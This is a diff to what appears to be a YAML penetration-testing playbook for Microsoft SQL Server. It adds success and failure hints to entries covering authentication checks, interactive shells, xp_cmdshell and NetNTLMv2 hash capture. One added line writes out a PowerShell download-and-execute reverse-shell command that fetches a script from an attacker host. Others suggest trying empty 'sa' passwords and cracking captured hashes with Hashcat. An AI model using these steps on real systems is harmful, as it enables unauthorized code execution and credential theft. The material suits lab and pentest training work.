@@ -23,6 +23,8 @@ techniques:
       - '[+] MSSQL {{TARGET}}:1433 [*] Microsoft SQL Server 2019 (name:SQL01) (Pwn3d!)'
     commonMistakes:
       - Not testing Windows Authentication (`-d {{DOMAIN}} --windows-auth`) vs SQL Server Authentication.
+    ifSuccess: MSSQL Authentication valid! If marked `(Pwn3d!)`, you have sysadmin rights to execute xp_cmdshell.
+    ifFailure: Login failed. Try `sa` with empty password or test default application passwords.
     references:
       - https://book.hacktricks.xyz/network-services-pentesting/pentesting-mssql-microsoft-sql-server
   - id: mssql-interactive-shell
@@ -36,6 +38,8 @@ techniques:
       - SQL (corp\sa  guest@master)>
     commonMistakes:
       - Omitting `-windows-auth` when using Active Directory domain credentials.
+    ifSuccess: Connected to MSSQL prompt! Run `SELECT @@version;` and check sysadmin role membership.
+    ifFailure: Connection rejected. Verify domain context or SQL Server Auth format.
     references:
       - https://book.hacktricks.xyz/network-services-pentesting/pentesting-mssql-microsoft-sql-server
   - id: mssql-xp-cmdshell
@@ -51,6 +55,8 @@ techniques:
       - 'NULL'
     commonMistakes:
       - User must have `sysadmin` role or EXECUTE permission on `xp_cmdshell` stored procedure.
+    ifSuccess: 'Command executed! Spawn a reverse shell: `xp_cmdshell "powershell -c IEX(New-Object Net.WebClient).DownloadString(''http://{{LHOST|10.10.14.2}}:8000/shell.ps1'')"`'
+    ifFailure: Permission denied on sp_configure. Try stealing NetNTLMv2 hash with xp_dirtree.
     references:
       - https://book.hacktricks.xyz/network-services-pentesting/pentesting-mssql-microsoft-sql-server
   - id: mssql-steal-netntlm
@@ -64,5 +70,7 @@ techniques:
       - '[*] Hash: mssql-svc::CORP:...'
     commonMistakes:
       - Starting the command before running `sudo responder -I tun0 -v` on your Kali machine.
+    ifSuccess: NetNTLMv2 hash captured in Responder! Crack with Hashcat mode 5600.
+    ifFailure: Outbound SMB blocked by firewall. Check internal linked database servers.
     references:
       - https://book.hacktricks.xyz/network-services-pentesting/pentesting-mssql-microsoft-sql-server
